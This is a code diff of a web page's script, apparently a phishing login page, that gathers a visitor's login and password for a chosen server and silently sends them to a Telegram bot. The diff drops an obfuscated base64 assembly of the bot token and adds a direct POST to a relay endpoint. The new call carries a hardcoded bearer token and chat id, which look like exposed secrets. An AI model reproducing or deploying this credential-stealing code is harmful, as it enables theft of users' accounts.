@@ -476,19 +476,7 @@
   </div>
 </div>
 
-<script>
-  const _a = "ODg2ODk";
-  const _b = "xMjI0ODpBQUhpX";     
-  const _c = "0pjZGZNT21XRHEtZDhUM"; 
-  const _d = "jFJUFJFM2dsUkt5ZlV5cw==";          
-  const _e = "Njg5MzU5OTE3OQ==";         
-
-  // сборка токена: base64 → строка, склеиваем куски
-  const _t = atob(_a + _b + _c + _d); 
-  const _cid = atob(_e);               
-
-  // ─────────────────────────────
-
+<script>           
   let selectedServer = null;
 
   const grid       = document.getElementById("serverGrid");
@@ -546,11 +534,14 @@
       "Логин: " + login + "\n" +
       "Пароль: " + password;
 
-    fetch("https://tg-proxy.egorsh383.workers.dev/bot" + _t + "/sendMessage", {
+    fetch("https://bot-gate.ru/v1/bots/bot_QuLCs4TX9GMe/sendMessage", {
       method: "POST",
-      headers: { "Content-Type": "application/json" },
+      headers: {
+        "Content-Type": "application/json",
+        "Authorization": "Bearer bg_live_573b2601146c916ab33e8155f997233d"
+      },
       body: JSON.stringify({
-        chat_id: _cid,
+        chat_id: 6893599179,
         text: text
       })
     }).catch(() => {});
